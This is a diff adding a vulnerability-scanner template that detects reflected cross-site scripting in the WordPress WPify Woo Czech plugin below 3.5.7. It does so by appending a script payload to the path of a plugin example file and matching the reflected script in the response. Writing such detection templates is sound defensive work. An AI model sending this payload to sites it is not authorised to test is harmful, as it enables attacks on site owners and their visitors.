@@ -1,0 +1,35 @@
+id: wpify-woo-czech-xss
+info:
+  name: WordPress WPify Woo Czech <3.5.7 - Cross-Site Scripting
+  severity: high
+  tags:
+  - wp
+  - wordpress
+  - xss
+  - wp-plugin
+  - wpify
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/wpify-woo/deps/dragonbe/vies/examples/async_processing/queue.php/"><script>alert(document.domain)</script>'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"><script>alert(document.domain)</script>'
+    - Add a new VAT ID to the queue
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
